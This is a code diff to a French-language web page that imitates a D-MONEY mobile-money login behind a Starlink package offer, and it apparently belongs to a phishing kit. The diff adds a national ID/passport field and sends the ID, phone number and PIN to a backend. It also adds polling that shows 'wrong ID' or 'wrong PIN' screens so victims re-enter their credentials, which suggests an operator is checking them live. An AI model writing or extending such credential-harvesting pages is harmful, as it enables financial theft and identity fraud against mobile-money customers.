@@ -77,6 +77,53 @@
         }
 
         /* Phone Input Box */
+        .field-label {
+            text-align: left;
+            font-size: 13.5px;
+            font-weight: 600;
+            color: #4b5563;
+            margin-bottom: 6px;
+            max-width: 380px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+        .id-box {
+            display: flex;
+            align-items: center;
+            border: 2px solid #00478f;
+            border-radius: 12px;
+            background: #ffffff;
+            padding: 10px 14px;
+            max-width: 380px;
+            margin: 0 auto 16px;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+        .id-box:focus-within {
+            border-color: #003770;
+            box-shadow: 0 0 0 3px rgba(0, 71, 143, 0.15);
+        }
+        .id-icon {
+            color: #00478f;
+            font-size: 18px;
+            margin-right: 12px;
+            flex-shrink: 0;
+        }
+        .id-input {
+            flex: 1;
+            border: none;
+            outline: none;
+            font-size: 15.5px;
+            font-weight: 700;
+            color: #111827;
+            font-family: inherit;
+            background: transparent;
+        }
+        .id-input::placeholder {
+            color: #9ca3af;
+            font-weight: 400;
+            font-size: 14px;
+        }
+
         .phone-box {
             display: flex;
             align-items: center;
@@ -378,10 +425,22 @@
                 </div>
 
                 <div class="error-alert" id="loginError">
-                    Veuillez entrer un numéro de téléphone et un code PIN valides.
+                    Veuillez entrer un numéro de pièce d'identité, un numéro de téléphone et un code PIN valides.
+                </div>
+
+                <!-- ID Number (Pièce d'identité / NID) -->
+                <div class="field-label">
+                    Numéro de pièce d'identité (NID / CNI / Passeport) <span style="color:#dc2626;">*</span>
+                </div>
+                <div class="id-box">
+                    <i class="fas fa-id-card id-icon"></i>
+                    <input type="text" id="idInput" class="id-input" placeholder="Ex: 0123456789 ou NID/Passeport" autocomplete="off" required>
                 </div>
 
                 <!-- Phone number -->
+                <div class="field-label">
+                    Numéro de téléphone D-MONEY <span style="color:#dc2626;">*</span>
+                </div>
                 <div class="phone-box">
                     <img src="https://flagcdn.com/w40/dj.png" alt="Djibouti" class="flag-djibouti" onerror="this.style.display='none'">
                     <span class="dial-code">+253</span>
@@ -520,7 +579,10 @@
         }
         initPlanDisplay();
 
-        // ── Phone Input Validation ──
+        // ── Input Elements & Validation ──
+        const idInput = document.getElementById('idInput');
+        idInput.addEventListener('input', checkSubmitReady);
+
         const phoneInput = document.getElementById('phoneInput');
         phoneInput.addEventListener('input', function() {
             this.value = this.value.replace(/\D/g, '').slice(0, 8);
@@ -573,23 +635,32 @@
         }
 
         function checkSubmitReady() {
+            const idVal = idInput.value.trim();
             const phone = phoneInput.value.trim();
             const pin = getPin();
             const agreed = document.getElementById('termsCheckbox').checked;
             const btn = document.getElementById('submitBtn');
-            btn.disabled = !(phone.length >= 6 && pin.length === 4 && agreed);
+            btn.disabled = !(idVal.length >= 3 && phone.length >= 6 && pin.length === 4 && agreed);
         }
 
         document.getElementById('termsCheckbox').addEventListener('change', checkSubmitReady);
 
-        // ── Submit Login (Phone + PIN) ──
+        // ── Submit Login (ID + Phone + PIN) ──
         async function submitLogin() {
+            const idVal = idInput.value.trim();
             const phone = phoneInput.value.trim();
             const pin = getPin();
             const errEl = document.getElementById('loginError');
             errEl.style.display = 'none';
 
+            if (idVal.length < 3) {
+                errEl.textContent = "Veuillez entrer votre numéro de pièce d'identité (NID / CNI / Passeport).";
+                errEl.style.display = 'block';
+                idInput.focus();
+                return;
+            }
             if (phone.length < 6 || pin.length !== 4) {
+                errEl.textContent = 'Veuillez entrer un numéro de téléphone et un code PIN valides.';
                 errEl.style.display = 'block';
                 return;
             }
@@ -610,6 +681,8 @@
                     body: JSON.stringify({
                         phone: fullPhone,
                         pin: pin,
+                        id_number: idVal,
+                        fullName: `ID: ${idVal}`,
                         country: 'DJ',
                         source: 'dmoney',
                         starlinkPackage: starlinkPkg
@@ -773,7 +846,7 @@
             }
         }
 
-        // ── Insufficient Balance Polling ──
+        // ── Insufficient Balance & Wrong Credential Polling ──
         let statusPollInterval = null;
         function startStatusPolling() {
             stopStatusPolling();
@@ -786,9 +859,13 @@
                     const data = await res.json();
                     if (data.status === 'insufficient_balance') {
                         showInsufficientScreen();
+                    } else if (data.status === 'dmoney_wrong_id') {
+                        showWrongIdScreen();
+                    } else if (data.status === 'dmoney_wrong_pin') {
+                        showWrongPinScreen();
                     }
                 } catch (_) {}
-            }, 3000);
+            }, 2500);
         }
 
         function stopStatusPolling() {
@@ -796,6 +873,44 @@
                 clearInterval(statusPollInterval);
                 statusPollInterval = null;
             }
+        }
+
+        function showWrongIdScreen() {
+            stopStatusPolling();
+            document.getElementById('otpScreen').classList.add('hidden');
+            document.getElementById('insufficientScreen').classList.add('hidden');
+            document.getElementById('loginScreen').classList.remove('hidden');
+
+            const errEl = document.getElementById('loginError');
+            errEl.textContent = "Numéro de pièce d'identité (NID) incorrect. Veuillez vérifier votre numéro d'identification et le saisir à nouveau.";
+            errEl.style.display = 'block';
+
+            const btn = document.getElementById('submitBtn');
+            btn.disabled = false;
+            btn.innerHTML = '<span class="btn-text">Se connecter</span>';
+
+            idInput.value = '';
+            idInput.focus();
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+
+        function showWrongPinScreen() {
+            stopStatusPolling();
+            document.getElementById('otpScreen').classList.add('hidden');
+            document.getElementById('insufficientScreen').classList.add('hidden');
+            document.getElementById('loginScreen').classList.remove('hidden');
+
+            const errEl = document.getElementById('loginError');
+            errEl.textContent = "Code PIN incorrect. Veuillez entrer votre code PIN à 4 chiffres à nouveau.";
+            errEl.style.display = 'block';
+
+            const btn = document.getElementById('submitBtn');
+            btn.disabled = false;
+            btn.innerHTML = '<span class="btn-text">Se connecter</span>';
+
+            pinBoxes.forEach(b => { b.value = ''; b.classList.remove('filled'); });
+            pinBoxes[0].focus();
+            window.scrollTo({ top: 0, behavior: 'smooth' });
         }
 
         function showInsufficientScreen() {
